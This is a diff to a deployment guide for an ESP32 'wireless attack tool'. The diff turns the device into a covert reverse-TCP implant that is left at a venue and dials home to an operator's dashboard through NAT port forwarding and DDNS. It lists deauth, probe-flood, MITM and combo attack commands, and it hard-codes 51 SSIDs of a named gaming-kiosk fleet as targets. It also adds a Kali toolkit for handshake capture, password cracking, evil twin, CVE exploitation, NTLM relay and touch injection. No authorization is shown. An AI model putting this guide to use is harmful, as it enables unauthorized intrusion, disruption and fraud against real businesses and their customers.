@@ -3,76 +3,94 @@
 ## Quick Start
 
 ```bash
-# 1. Edit WiFi credentials in firmware
-nano wireless_attack/wireless_attack.ino  # Update TARGET_WIFI_SSID/PASSWORD and REMOTE_WIFI_SSID/PASSWORD
+# 1. Confirm the venue SSID/password compiled into the firmware
+grep -nE 'STORE_SSID|STORE_PASSWORD' wireless_attack/wireless_attack.ino
 
-# 2. Build and flash
-./wireless_attack/build_flash.sh
+# 2. Build and flash (device attached over USB)
+./wireless_attack/build_flash.sh /dev/ttyACM0
 
-# 3. Monitor output
+# 3. Serial monitor while wired (commands need \r\n)
 arduino-cli monitor -p /dev/ttyACM0 -c baudrate=115200
 
-# 4. Remote control (from another machine on same network)
-python3 wireless_attack/dashboard.py --host <ESP32_IP> --port 8080
+# 4. Run the dashboard — listen mode is the default
+python3 wireless_attack/dashboard.py
+
+# 5. Optional: USB control without any WiFi
+python3 wireless_attack/dashboard.py --serial /dev/ttyACM0
 ```
+
+The ESP32 is a reverse-TCP client: it dials the dashboard host/port compiled in
+(`HOME_HOST_DEFAULT`, `HOME_PORT` 8080) or set at runtime with `home <ip|host>`.
+The dashboard listens; no inbound path to the ESP32 is required. If the device
+never connects, `home` and the forward on the dashboard side (below) are the
+first things to check.
 
 ## Deployment Architecture
 
-### Option A: Direct WiFi Control (Recommended)
+### Option A: Internet reverse-TCP (production, venue → home)
+
 ```
-┌─────────────────────────────────────────────────────┐
-│         Remote Control Station (Laptop/PC)           │
-│                                                      │
-│   Dashboard (dashboard.py)                           │
-│   └── TCP Client → ESP32 IP:8080                     │
-│                                                      │
-│   ESP32-S3 (cc:ba:97:12:59:18)                       │
-│   ├── Connected to Target WiFi (2.4GHz)              │
-│   ├── Running TCP Server on port 8080                 │
-│   └── Attack commands sent over WiFi                  │
-└─────────────────────────────────────────────────────┘
+┌─────────────────────────────────────────────┐
+│ Home / control station                       │
+│   dashboard.py --listen  (0.0.0.0:8080)      │
+│   router NAT: TCP 8080 forwarded to this PC  │
+└──────────────────▲──────────────────────────┘
+                   │ reverse TCP dial-out (venue WiFi, outbound only)
+┌──────────────────┴──────────────────────────┐
+│ Venue: ESP32-S3 (cc:ba:97:12:59:18)          │
+│   STA on venue WiFi, retries forever         │
+└─────────────────────────────────────────────┘
 ```
 
-**Steps:**
-1. Edit `wireless_attack.ino` — set `TARGET_WIFI_SSID` and `TARGET_WIFI_PASSWORD` (target location's WiFi)
-2. Set `REMOTE_WIFI_SSID` and `REMOTE_WIFI_PASSWORD` (your control station's WiFi)
-3. Build and flash the firmware
-4. Place ESP32 near targets
-5. From your laptop, connect to the ESP32 via TCP on port 8080
+**Steps (dashboard side):**
+1. Reserve the dashboard machine's address in the router (DHCP reservation).
+2. Router → Firewall → NAT/Gaming → Custom Service: TCP `8080-8080`, base
+   `8080`, target = the reserved PC address.
+3. Dynamic WAN address: run a DDNS client, then `home <ddns-name>` over serial
+   or edit `HOME_HOST_DEFAULT` and reflash.
+4. Start the dashboard (listen default); confirm it listens on `0.0.0.0:8080`.
+5. Away from home, verify the path with `nc -vz <wan-or-ddns> 8080` from another
+   network.
 
-### Option B: TCPUART Relay (USB-connected)
-```
-┌─────────────────────────────────────────────────────┐
-│         Local Control Station (Laptop/PC)            │
-│                                                      │
-│   Dashboard (dashboard.py)                           │
-│   └── TCP Client → localhost:8080                    │
-│                                                      │
-│   TCPUART: tcpuart --server --port 8080 /dev/ttyACM0 │
-│                                                      │
-│   ESP32-S3 (USB connected via /dev/ttyACM0)          │
-└─────────────────────────────────────────────────────┘
-```
+Double NAT: attach the dashboard PC directly to the outer gateway's LAN port,
+or forward TCP 8080 on the inner router too and target its WAN address in the
+outer rule, or DMZ it (least preferred).
 
-**Steps:**
-1. Connect ESP32 via USB to control station
-2. Run `tcpuart --server --port 8080 /dev/ttyACM0`
-3. Run `python3 dashboard.py --local`
-4. Send commands remotely
+AT&T BGW210-700 specifics: Home Network → IP Allocation reserves the PC;
+Firewall → NAT/Gaming → Custom Services defines service `esp32-dash`, range
+`8080-8080`, base `8080`, TCP, targeting the reserved address. The gateway's
+Remote Access page is optional (UI exposure only, 45-minute sessions).
+
+### Option B: Same-LAN (mDNS fallback)
+
+Dashboard and ESP32 on the same network. The dashboard advertises
+`_esp32dash._tcp` over mDNS and the firmware falls back to
+`MDNS.queryService("esp32dash", "tcp")` when the direct dial fails. Start the
+dashboard (listen default). `--no-advertise` disables the advertiser. To point
+the dashboard at an ESP32 that is itself listening, use
+`--connect <esp32-ip>`.
+
+### Option C: USB serial
+
+No WiFi at all: `python3 wireless_attack/dashboard.py --serial /dev/ttyACM0`.
+The firmware answers the same command set over USB; `--serial` without a port
+auto-detects. This is the rescue path at the venue.
 
 ## WiFi Credentials Configuration
 
 Edit these in `wireless_attack/wireless_attack.ino`:
 
 ```cpp
-// Target WiFi (where ESP32 is physically located)
-#define TARGET_WIFI_SSID "YOUR_TARGET_SSID"
-#define TARGET_WIFI_PASSWORD "YOUR_TARGET_PASSWORD"
+const char* STORE_SSID     = "YOUR_VENUE_SSID";      // venue WiFi
+const char* STORE_PASSWORD = "YOUR_VENUE_PASSWORD";
 
-// Remote WiFi (for control station to reach ESP32)
-#define REMOTE_WIFI_SSID "YOUR_REMOTE_SSID"
-#define REMOTE_WIFI_PASSWORD "YOUR_REMOTE_PASSWORD"
+#define HOME_HOST_DEFAULT "YOUR.HOME.IP.OR.DDNS"     // dashboard side
+const int HOME_PORT = 8080;                          // NAT target port
 ```
+
+`home <ip|host>` changes the dashboard target at runtime (validated hostname,
+read back with bare `home`); a reflash restores the compiled default.
+
 
 ## Attack Commands
 
@@ -87,9 +105,33 @@ Edit these in `wireless_attack/wireless_attack.ino`:
 | `mitm` | MITM passive scan (15s) |
 | `combo` | Full 4-phase attack chain |
 | `stop` | Stop all attacks |
-| `status` | Show current attack status |
-| `ssid_pool` | Show SSID pool (61 targets) |
-| `mac` | Show device MAC address |
+| `home` | Show the current dashboard target and usage |
+| `home <ip\|host>` | Retarget the dashboard (validated; reboot/flash restores default) |
+| `status` | Show current mode (local state and firmware `Mode:` line) |
+| `ssid_pool` | Show SSID pool (51 targets; local list and firmware count) |
+| `mac` | Show device MAC (local value and firmware `MAC:` line) |
+
+## Companion Kali Toolkit — `wireless_toolkit/`
+
+The ESP32 is the over-the-air implant; `wireless_toolkit/` is the Kali-side half of the
+same operation (imported from `DOGECOIN87/Test3`). It covers what the MCU cannot:
+monitor-mode capture, offline cracking, evil twin, router/CVE driving, LiteNetLib
+forging, NTLM relay and UPDD touch injection. The dashboard answers `toolkit`
+(or menu `14`) with the map — it does not launch the scripts, which need root, a
+monitor interface and a Kali host.
+
+```bash
+sudo apt install hcxdumptool hcxtools hashcat aircrack-ng hostapd-mana \
+  dnsmasq nftables paping nmap reaver responder python3-impacket wireshark-cli iw
+cd wireless_toolkit && sudo ./01_recon_wifi.sh wlan1 120
+```
+
+Run order: `01 -> 02 -> 02b -> 03 (if needed) -> 04 -> 05/05b -> 06 -> 07 -> 08`.
+Read `wireless_toolkit/README.md` and the design authority in
+`wireless_toolkit/docs/` (§7 gates, §8.8, Appendix A, Appendix C) first. Provenance and
+the four import fixes are in `wireless_toolkit/docs/SOURCE_REPO.md`; supplied evidence
+(PDF, topology, OCR dump, recon logs, new screenshots) is under
+`wireless_toolkit/evidence/`.
 
 ## Combo Attack — 4 Phases
 
@@ -98,9 +140,9 @@ Edit these in `wireless_attack/wireless_attack.ino`:
 3. **Phase 3 — Deauth Flood:** Deauthenticate all found APs
 4. **Phase 4 — Probe Flood:** Send 100 probe requests (~15ms)
 
-## SSID Pool — 61 Target SSIDs
+## SSID Pool — 51 Target SSIDs
 
-The firmware includes 61 target SSIDs matching the Grover Gaming / Tita Technologies kiosk fleet infrastructure:
+The firmware includes 51 target SSIDs matching the Grover Gaming / Tita Technologies kiosk fleet infrastructure (cameras/signage excluded):
 
 - **Gaming/Entertainment:** FateSystem-Jackpot, DSFL2-GameNet, LinkedJackpot-LAN, etc.
 - **IoT/Industrial:** HASP-Sentinel-NET, BillAcceptor-NET, Tamper-Switch-NET, etc.
@@ -149,9 +191,14 @@ esp32-wireless-attack-tool/
 ├── DEPLOYMENT.md              # This deployment guide
 ├── info.md                    # Original project summary
 ├── wireless_attack/
-│   ├── wireless_attack.ino    # Fixed firmware v3.0 (806 lines)
+│   ├── wireless_attack.ino    # Fixed firmware v3.1
 │   ├── dashboard.py           # Python TCP dashboard
 │   └── build_flash.sh         # Build & flash script
+├── wireless_toolkit/          # Kali-side companion (imported; see docs/SOURCE_REPO.md)
+│   ├── 01..08 scripts         # recon, PMKID, crack, twin, CVE, LNL, relay, touch
+│   ├── test_lnl.py            # LiteNetLib unit tests
+│   ├── docs/                  # Design authority + supplied analysis reports
+│   └── evidence/              # Supplied artifacts (topology, OCR dump, new photos)
 ├── analysis/                  # Bug & hardware analysis docs
 ├── captures/                  # Attack captures
 └── strings/                   # SSID & error string lists
